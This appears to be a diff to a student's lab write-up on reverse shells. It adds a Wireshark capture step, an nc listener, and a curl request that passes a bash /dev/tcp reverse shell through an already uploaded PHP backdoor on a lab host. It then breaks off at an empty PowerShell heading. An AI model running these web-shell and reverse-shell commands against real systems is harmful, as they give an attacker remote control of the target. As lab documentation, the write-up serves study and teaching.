@@ -38,3 +38,45 @@ bash -i >& /dev/tcp/YOUR_KALI_IP/4449 0>&1
 * `0>&1` | Redirect stdin from that same TCP connection
    * `stdin` — keyboard/commands going in
 
+<img width="446" height="83" alt="image" src="https://github.com/user-attachments/assets/8f0a16c7-e7e3-473f-a10c-2bddbf2b0632" />
+
+### Wireshark Capture
+
+#### Run a few commands using the nc listener 
+
+```bash
+id
+ls 
+whoami
+```
+
+#### Capture
+
+<img width="762" height="331" alt="image" src="https://github.com/user-attachments/assets/418b423b-dad8-46aa-838f-74e64d111e82" />
+
+
+## Reverse shell via Pippen Webshell
+
+We already have simple-backdoor.php uploaded to pippen, so leveraging that we can upload a simple reverse shell to pippen then use it 
+
+
+### Start your listener
+
+```bash
+nc -lvnp 4449
+```
+
+### Run the simple reverse shell
+
+```bash
+curl -G "http://10.0.5.25/upload/simple-backdoor.php" --data-urlencode "cmd=bash -i >& /dev/tcp/10.0.17.37/4449 0>&1"
+```
+
+The `-G` flag sends it as a GET request and `--data-urlencode` handles all the special characters (`>&`, `&`, spaces) automatically so you don't have to manually encode anything.
+
+<img width="488" height="96" alt="image" src="https://github.com/user-attachments/assets/ec665f2f-414f-4449-860a-8ada701f39f3" />
+
+
+## Windows Powershell Reverse Shell
+
+
